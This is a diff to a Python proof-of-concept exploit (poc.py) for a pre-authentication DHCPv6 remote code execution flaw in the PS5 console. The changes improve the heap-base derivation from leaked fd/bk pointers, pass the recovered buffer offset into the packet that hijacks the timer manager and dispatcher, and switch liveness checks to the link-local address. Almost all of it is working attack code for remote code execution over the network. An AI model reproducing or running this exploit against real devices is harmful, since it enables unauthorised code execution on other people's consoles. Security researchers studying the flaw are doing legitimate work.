@@ -25,7 +25,7 @@ Advertisements: pip install scapy
 
 Usage:
     Linux:   sudo python3 poc.py --iface eth0
-    Windows: python poc.py --ifindex 2 --target-ip 10.77.0.2
+    Windows: python poc.py --ifindex 2
 
 Then trigger "Test Internet Connection" on the PS5.
 
@@ -528,34 +528,52 @@ def derive_N(addr, pref, valid, fw):
 
     vprint(f'  [LEAK] fd = 0x{fd:016x}  bk = 0x{bk:016x}')
 
-    # bk points to whichever receive-slot header was active for this boot:
-    # normally N+buf_hdr, but sometimes the warm/alt slot N+buf_hdr+0x118.
-    # N is n_align-aligned, so try the nominal offset first, then align-down.
     n_lo, n_hi = fw['n_range']
     align = fw['n_align']
-    candidates = [bk - fw['buf_hdr'], bk & ~(align - 1)]
-    N = None
-    for cand in candidates:
-        fd_off = fd - cand
-        if (cand % align == 0 and n_lo <= cand <= n_hi
-                and fw['pool_start'] <= fd_off <= fw['pool_end']):
-            N = cand
-            break
-    if N is None:
-        vprint(f'  [LEAK] REJECT: bk=0x{bk:x} fd=0x{fd:x} (candidates '
-               f'{", ".join(hex(c) for c in candidates)})')
-        return None
+    ps, pe = fw['pool_start'], fw['pool_end']
+    std_hdr = fw['buf_hdr']
 
-    fd_off = fd - N
-    vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}')
-    return N
+    # Scan all aligned buf_hdr offsets where fd also lands in the pool.
+    # Prefer buf_hdr >= std_hdr (buffer only moves forward) and closest.
+    remainder = bk % align
+    candidates = []
+    for buf_hdr in range(remainder, pe, align):
+        if buf_hdr < ps:
+            continue
+        N = bk - buf_hdr
+        if not (n_lo <= N <= n_hi):
+            continue
+        fd_off = fd - N
+        if ps <= fd_off <= pe:
+            before = buf_hdr < std_hdr
+            dist = abs(buf_hdr - std_hdr)
+            candidates.append((before, dist, N, fd_off, buf_hdr))
+
+    if candidates:
+        candidates.sort()
+        for i, (bf, d, n, fo, bh) in enumerate(candidates):
+            tag = '*' if i == 0 else ' '
+            vprint(f'  [LEAK] {tag} candidate: N=0x{n:x}  buf_hdr=0x{bh:x}'
+                   f'  fd_off=0x{fo:x}  dist=0x{d:x}'
+                   f'{"  (before std)" if bf else ""}')
+        _, _, N, fd_off, buf_hdr = candidates[0]
+        if len(candidates) > 1:
+            print(f'  [LEAK] {len(candidates)} candidates — '
+                  f'picked buf_hdr=0x{buf_hdr:x} (dist=0x{candidates[0][1]:x})')
+        vprint(f'  [LEAK] VALID: N=0x{N:x}  fd_off=0x{fd_off:x}'
+               f'  (buf_hdr=0x{buf_hdr:x})')
+        return N, buf_hdr
+
+    vprint(f'  [LEAK] REJECT: no candidate produced valid N '
+           f'(bk=0x{bk:x} fd=0x{fd:x})')
+    return None, 0
 
 
 # ─── Exchange 2: Code Execution ───────────────────────────────────
 
-def craft_exploit(N, txid, cid, iaid, message, fw):
+def craft_exploit(N, actual_buf_hdr, txid, cid, iaid, message, fw):
     TMR6 = N + fw['timer_mgr']
-    BUF  = N + fw['buf_recv']
+    BUF  = N + actual_buf_hdr + 0x28
     DISP = N + fw['dispatcher']
     FUNC = N + fw['sendnotif']
     STRUCT_PTR = BUF + DS_OFF
@@ -668,8 +686,6 @@ def main():
                              f'available: {", ".join(FIRMWARE_OFFSETS)})')
     parser.add_argument('--message', default='DHCPv6 RCE - Pre-Auth Network Only',
                         help='Notification message to display on PS5 screen')
-    parser.add_argument('--target-ip', default='10.77.0.2',
-                        help='PS5 IPv4 address for ping checks')
     parser.add_argument('-v', '--verbose', action='store_true',
                         help='Verbose output: log every packet, RA send, '
                              'leak derivation, and timing')
@@ -701,12 +717,6 @@ def main():
     vprint(f'  [NET] Interface: {_ifname} (index={_ifindex})')
     vprint(f'  [NET] Link-local IPv6: {ll or "NONE — this may prevent DHCPv6 binding"}')
     vprint(f'  [NET] Firmware offsets: {", ".join(f"{k}=0x{v:x}" if isinstance(v, int) else f"{k}={v}" for k, v in fw.items())}')
-
-    alive = ping_alive(args.target_ip)
-    if not alive:
-        print(f'  [!] Cannot ping {args.target_ip} — is the PS5 on?')
-    else:
-        vprint(f'  [NET] PS5 at {args.target_ip} responds to ping')
 
     sock, ifidx = create_socket()
 
@@ -777,7 +787,7 @@ def main():
             send_pkt(sock, cycle_pkt, rs, ifidx)
             continue
 
-        N = derive_N(addr, pref, valid, fw)
+        N, actual_buf_hdr = derive_N(addr, pref, valid, fw)
         if N is None:
             print(f'[!] Leak rejected — sending short Reply to cycle heap state')
             vprint(f'  [HEAP] Replying with 1s lease to free/realloc PS5 buffers')
@@ -806,7 +816,7 @@ def main():
         return 1
 
     # ── Exchange 2: Code Execution ─────────────────────────────────
-    print(f'\n[*] Preparing exploit payload (N=0x{N:x})...')
+    print(f'\n[*] Preparing exploit payload (N=0x{N:x}, buf=N+0x{actual_buf_hdr + 0x28:x})...')
 
     for attempt in range(8):
         if attempt == 2:
@@ -825,7 +835,7 @@ def main():
         iaid = extract_iaid(opts.get(OPT_IA_NA, b''))
         print(f'[+] Got Solicit from {src}')
 
-        pkt = craft_exploit(N, txid, cid, iaid, args.message, fw)
+        pkt = craft_exploit(N, actual_buf_hdr, txid, cid, iaid, args.message, fw)
         vprint(f'  [SEND] Exploit Advertise ({len(pkt)}B) to {src}')
         vprint(f'  [SEND] Payload targets: timer_mgr=N+0x{fw["timer_mgr"]:x}, '
                f'dispatcher=N+0x{fw["dispatcher"]:x}, '
@@ -836,14 +846,15 @@ def main():
         wait_msg(sock, [DHCP6_REQUEST], timeout=3)
 
         print(f'[*] Checking system stability...')
+        ping_target = f'{src.split("%")[0]}%{_ifname}'
         time.sleep(2)
-        alive = ping_alive(args.target_ip)
+        alive = ping_alive(ping_target)
         print(f'[*] System {"ALIVE" if alive else "DEAD"} at +2s')
 
         if alive:
             for t in [5, 10]:
                 time.sleep(3)
-                a = ping_alive(args.target_ip, timeout=1)
+                a = ping_alive(ping_target, timeout=1)
                 print(f'[*] System {"ALIVE" if a else "DEAD"} at +{t}s')
                 if not a:
                     break
